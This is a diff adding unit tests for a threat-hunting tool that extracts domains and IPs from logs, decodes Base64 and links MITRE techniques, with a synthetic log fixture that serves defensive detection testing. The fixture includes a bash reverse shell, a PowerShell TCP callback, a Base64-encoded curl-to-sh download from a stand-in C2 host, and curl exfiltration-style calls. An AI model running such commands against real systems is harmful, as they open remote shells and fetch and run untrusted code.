@@ -952,6 +952,8 @@ class TestTraceHunt(unittest.TestCase):
         diag_src = trace_report.render_typst_diagram(report)
         _assert_balanced_typst(diag_src, "render_typst_diagram")
         self.assertIn('#heading(level: 1, "Report #1 _test_ \\"quoted\\"")', diag_src)
+        self.assertIn("flipped: true,", diag_src)
+        self.assertIn("columns: (16%, 12%, 1fr, 8%),", diag_src)
         self.assertIn('table.header(strong("Tactic"), strong("Technique"), strong("Name"), strong("Findings"))', diag_src)
         self.assertIn('table.header(strong("Host / IP")', diag_src)
         self.assertIn('table.header(strong("Timestamp")', diag_src)
@@ -997,6 +999,8 @@ class TestTraceHunt(unittest.TestCase):
             with open(ext_p, encoding="utf-8") as fh:
                 ext_src = fh.read()
             _assert_balanced_typst(ext_src, "write_extract_typst")
+            self.assertIn("flipped: true,", ext_src)
+            self.assertIn("columns: (2.2em, 11%, 9%, 11%, 9%, 1.35fr, 1fr),", ext_src)
             self.assertIn('table.header(strong("#")', ext_src)
             self.assertIn('strong("#")', ext_src)
             self.assertIn('#heading(level: 1, "Extract #1 _test_ \\"q\\"")', ext_src)
@@ -1019,6 +1023,126 @@ class TestTraceHunt(unittest.TestCase):
                 for fp in (diag_p, styled_p, ext_p, mp_p):
                     ok, msg = trace_report.compile_typst_file(fp, "pdf")
                     self.assertTrue(ok, f"typst compile failed for {fp}: {msg}")
+
+    def test_selective_ioc_extraction_fqdn_ip_cli_and_unique(self) -> None:
+        env = os.environ.copy()
+        env["PYTHONPATH"] = _SRC_DIR
+        with tempfile.TemporaryDirectory(prefix="mh_ioc_ext_") as tmp:
+            log_p = os.path.join(tmp, "net.log")
+            b64_cmd = base64.b64encode(b"curl -s https://c2.evil.invalid/stage.sh -o /tmp/stage.sh").decode("ascii")
+            lines = [
+                "2026-12-11 09:00:00 curl -s https://exfil.drop.invalid/upload -o /tmp/a.bin",
+                "2026-12-11 09:01:00 ssh admin@10.10.10.50",
+                "2026-12-11 09:02:00 bash -i >& /dev/tcp/198.51.100.7/4444 0>&1",
+                "2026-12-11 09:03:00 nslookup dc01.corp.local",
+                f"2026-12-11 09:04:00 echo {b64_cmd} | base64 -d | sh",
+                "2026-12-11 09:05:00 curl -s https://exfil.drop.invalid/beacon -o /tmp/b.bin",
+                # Noise that must NOT show up as FQDN/IP
+                "2026-12-11 09:06:00 python3 /tmp/ldap.py --target 127.0.0.1",
+                "2026-12-11 09:07:00 powershell -c New-Object System.Net.Sockets.TCPClient('198.51.100.7',4444)",
+            ]
+            with open(log_p, "w", encoding="utf-8") as fh:
+                fh.write("\n".join(lines) + "\n")
+
+            out_csv = os.path.join(tmp, "iocs.csv")
+            p_occ = subprocess.run(
+                [
+                    sys.executable, "-B", "-m", "motlhala", "trace",
+                    f"wkst01:edr={log_p}",
+                    "--extract", "fqdn,ip",
+                    "--extract-out", out_csv,
+                ],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_occ.returncode, 0, p_occ.stderr)
+            # Standalone --extract without -o should NOT leave a stray motlhala_trace.csv
+            self.assertTrue(os.path.isfile(out_csv))
+
+            with open(out_csv, encoding="utf-8", newline="") as fh:
+                rows = list(csv.DictReader(fh))
+            self.assertTrue(rows)
+            for col in (
+                "ts", "ioc_type", "ioc_value", "source_host", "mitre_tactics",
+                "mitre_techniques", "mitre_urls", "first_seen", "last_seen",
+                "hit_count", "event_text", "decoded_text",
+            ):
+                self.assertIn(col, rows[0])
+
+            pairs = {(r["ioc_type"], r["ioc_value"].lower()) for r in rows}
+            for expected in (
+                ("fqdn", "exfil.drop.invalid"),
+                ("fqdn", "dc01.corp.local"),
+                ("fqdn", "c2.evil.invalid"),
+                ("ip", "10.10.10.50"),
+                ("ip", "198.51.100.7"),
+            ):
+                self.assertIn(expected, pairs, f"Missing {expected} in {sorted(pairs)}")
+
+            # Ensure filenames, loopback, and .NET namespaces were NOT extracted as FQDNs/IPs
+            vals_low = {r["ioc_value"].lower() for r in rows}
+            for noise in ("ldap.py", "127.0.0.1", "system.net.sockets.tcpclient", "net.sockets.tcpclient"):
+                self.assertNotIn(noise, vals_low, f"Unexpected noise IOC {noise} in {sorted(vals_low)}")
+
+            # Verify Base64 decoded value & MITRE link are attached to c2.evil.invalid row
+            c2_row = next(r for r in rows if r["ioc_value"].lower() == "c2.evil.invalid")
+            self.assertEqual(c2_row["ts"], "2026-12-11 09:04:00")
+            self.assertIn("https://c2.evil.invalid/stage.sh", c2_row["decoded_text"])
+            self.assertIn("https://attack.mitre.org/techniques/", c2_row["mitre_urls"])
+
+            # Unique rollup deduplicates exfil.drop.invalid (2 hits: 09:00 and 09:05)
+            uniq_csv = os.path.join(tmp, "unique.csv")
+            p_uniq = subprocess.run(
+                [
+                    sys.executable, "-B", "-m", "motlhala", "trace",
+                    f"wkst01:edr={log_p}",
+                    "--extract", "fqdn,ip",
+                    "--extract-unique",
+                    "--extract-out", uniq_csv,
+                ],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_uniq.returncode, 0, p_uniq.stderr)
+            with open(uniq_csv, encoding="utf-8", newline="") as fh:
+                urows = list(csv.DictReader(fh))
+            exfil_u = [r for r in urows if r["ioc_value"].lower() == "exfil.drop.invalid"]
+            self.assertEqual(len(exfil_u), 1)
+            self.assertEqual(exfil_u[0]["hit_count"], "2")
+            self.assertEqual(exfil_u[0]["first_seen"], "2026-12-11 09:00:00")
+            self.assertEqual(exfil_u[0]["last_seen"], "2026-12-11 09:05:00")
+
+            # Invalid IOC type fails fast with rc=2
+            p_bad = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", log_p, "--extract", "bogus"],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_bad.returncode, 2)
+            self.assertIn("Unknown IOC type", p_bad.stderr)
+
+            # Standalone --only-host filters both findings and --extract CSVs
+            multi_p = os.path.join(tmp, "multi_hosts.csv")
+            with open(multi_p, "w", encoding="utf-8", newline="") as fh:
+                w = csv.writer(fh)
+                w.writerow(["ts", "host", "text"])
+                w.writerow(["2026-12-11 11:00:00", "web01", "curl -s https://only-web01.invalid/a -o /tmp/a"])
+                w.writerow(["2026-12-11 11:01:00", "app02", "curl -s https://only-app02.invalid/b -o /tmp/b"])
+                w.writerow(["2026-12-11 11:02:00", "db03", "ssh root@10.99.99.99"])
+            foc_csv = os.path.join(tmp, "focused.csv")
+            p_foc = subprocess.run(
+                [
+                    sys.executable, "-B", "-m", "motlhala", "trace", multi_p,
+                    "--ts-col", "ts", "--host-col", "host", "--event-col", "text",
+                    "--only-host", "web01,db03",
+                    "--extract", "fqdn,ip", "--extract-out", foc_csv,
+                ],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_foc.returncode, 0, p_foc.stderr)
+            with open(foc_csv, encoding="utf-8", newline="") as fh:
+                frows = list(csv.DictReader(fh))
+            fvals = {r["ioc_value"].lower() for r in frows}
+            self.assertIn("only-web01.invalid", fvals)
+            self.assertIn("10.99.99.99", fvals)
+            self.assertNotIn("only-app02.invalid", fvals)
 
 
 
